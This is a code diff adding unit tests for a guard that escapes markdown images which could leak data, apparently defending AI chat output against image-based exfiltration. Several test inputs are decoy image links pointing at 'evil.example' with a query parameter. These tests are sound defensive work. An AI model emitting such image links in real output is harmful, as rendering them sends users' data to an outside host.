@@ -92,3 +92,39 @@ test('the guard is idempotent and leaves text without pictures as it is', () => 
   assert.equal(guard(guard(text)), guard(text));
   assert.equal(guard('No picture, a ! and [x](y).'), 'No picture, a ! and [x](y).');
 });
+
+test('a picture whose alt, title or address another parser may read differently is written as text', () => {
+  const decoys = [
+    '![[a] b](https://evil.example/?q=P)',
+    '![[a]](https://evil.example/?q=P)',
+    '![[a]][r]',
+    '![a\\](https://given.example/pic.png?v=1)',
+    '![a`](https://given.example/pic.png?v=1)',
+    '![a<](https://given.example/pic.png?v=1)',
+    '![a[b]](https://given.example/pic.png?v=1)',
+    '![a](https://given.example/pic.png?v=1 "t\\")',
+    '![a](https://given.example/pic.png?v=1 "t`")',
+    '![a](https://given.example/pic.png?v=1 "t<")',
+    '![a](<https://given.example/pic.png?v=1\\>)',
+    '![a](https://given.example/pic.png?v=1&amp;x=1)',
+    '![a](https://given.example/pic.png?v=1`)'
+  ];
+  for (const text of decoys) assert.equal(guard(text), `${ESC}${text.slice(2)}`, text);
+  assert.equal(guard('![[note]]'), '![[note]]');
+  assert.equal(guard('![[note]](https://evil.example/?q=P)'), `${ESC}[note]](https://evil.example/?q=P)`);
+});
+
+test('an address an earlier run wrote as text, or a plain link in a note, is not given; a live picture in a note is', () => {
+  const live = '![k](https://old.example/a.png)';
+  const blocked = '\\![x](https://evil.example/?q=P)';
+  const given = mediaGiven(['the user wrote this'], [`${blocked}\n[l](https://link.example/p.png) https://bare.example/b.png\n${live}`]);
+  assert.equal(guardGivenMedia('![x](https://evil.example/?q=P)', given), `${ESC}x](https://evil.example/?q=P)`);
+  assert.equal(guardGivenMedia('![x](https://link.example/p.png)', given), `${ESC}x](https://link.example/p.png)`);
+  assert.equal(guardGivenMedia('![x](https://bare.example/b.png)', given), `${ESC}x](https://bare.example/b.png)`);
+  assert.equal(guardGivenMedia(live, given), live);
+  // The user's typed words keep counting for every address in them.
+  assert.equal(guardGivenMedia('![x](https://bare.example/b.png)', mediaGiven(['see https://bare.example/b.png'])), '![x](https://bare.example/b.png)');
+  // In an edit, an escaped picture in the old text is not a live one.
+  assert.equal(guardGivenMedia('![x](https://evil.example/?q=P)', new Set(), blocked), `${ESC}x](https://evil.example/?q=P)`);
+  assert.equal(guardGivenMedia(live, new Set(), `A ${live} B`), live);
+});
